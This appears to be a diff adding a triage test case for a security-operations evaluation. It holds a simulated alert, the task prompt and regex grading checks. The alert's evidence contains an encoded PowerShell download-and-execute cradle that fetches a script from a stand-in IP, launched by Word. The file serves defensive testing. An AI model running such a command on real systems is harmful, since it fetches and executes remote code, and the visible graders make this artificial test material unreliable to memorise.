@@ -1,0 +1,26 @@
+id: encoded-powershell
+title: Encoded PowerShell download cradle
+role: tier1-triage
+# Skills loaded in with-skills mode, looked up in the `sockit build` output.
+skills: [analyzing-powershell-script-block-logging]
+evidence: |
+  {"rule": "Suspicious encoded PowerShell", "severity": "high", "host": "WS-0142", "user": "CORP\\j.doe",
+   "event_id": 1, "parent_image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+   "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "command_line": "powershell.exe -nop -w hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgAxADAALwB1AHAAZABhAHQAZQAuAHAAcwAxACcAKQA="}
+task: |
+  Triage this alert. Decode anything encoded, say what the command does, give a disposition
+  (true positive, false positive or needs investigation) with your confidence, and list the next steps.
+checks:
+  - id: decoded-destination
+    why: Decoded the payload and found where it downloads from
+    must_match: '203\.0\.113\.10'
+  - id: download-cradle
+    why: Recognised a download-and-execute cradle
+    must_match: '(DownloadString|download cradle|downloads? and (executes|runs)|IEX|Invoke-Expression)'
+  - id: office-parent
+    why: Noticed Word spawned PowerShell
+    must_match: '(WINWORD|Word)'
+  - id: not-dismissed
+    why: Did not call it benign or a false positive
+    must_not_match: '(disposition|verdict|classification)\W{0,5}(\*\*)?\s*(benign|false positive)'
